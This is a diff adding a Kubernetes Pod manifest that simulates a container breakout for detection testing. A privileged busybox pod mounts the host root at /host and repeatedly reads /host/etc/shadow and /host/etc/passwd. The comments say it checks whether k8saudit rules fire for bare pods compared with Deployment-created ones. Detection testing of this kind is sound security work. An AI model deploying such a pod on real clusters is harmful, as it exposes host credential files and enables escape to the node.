@@ -1,0 +1,52 @@
+# Attack scenario 1 (bare-pod variant): Container breakout via hostPath volume mount
+# MITRE ATT&CK: T1611 | CVE-2024-21626 class
+#
+# This is the DIRECTLY-created (bare pod) counterpart to
+# hostpath-escape-deployment.yaml. It is created by the user's own kubectl
+# identity via a direct "create pods" API call - the exact event shape the
+# k8saudit "Create Privileged Pod" / "Create Sensitive Mount Pod" rules are
+# written to match. Comparing detection of this vs. the Deployment-wrapped
+# version isolates whether creation via a controller chain (scheduler-created)
+# evades the stock k8saudit rules.
+#
+# NOTE: bare pods do not survive spot-node interruptions. This one is for the
+# detection-firing test only; the Deployment version is used where the workload
+# must persist.
+
+apiVersion: v1
+kind: Pod
+metadata:
+  name: hostpath-escape-barepod
+  namespace: vulnerable
+  labels:
+    attack: hostpath-escape-bare
+    mitre-technique: T1611
+spec:
+  containers:
+    - name: attacker
+      image: busybox:1.36
+      securityContext:
+        privileged: true
+      command: ["/bin/sh", "-c"]
+      args:
+        - |
+          while true; do
+            cat /host/etc/shadow > /dev/null 2>&1
+            cat /host/etc/passwd > /dev/null 2>&1
+            sleep 15
+          done
+      volumeMounts:
+        - name: host-root
+          mountPath: /host
+      resources:
+        requests:
+          cpu: 20m
+          memory: 32Mi
+        limits:
+          cpu: 50m
+          memory: 64Mi
+  volumes:
+    - name: host-root
+      hostPath:
+        path: /
+        type: Directory
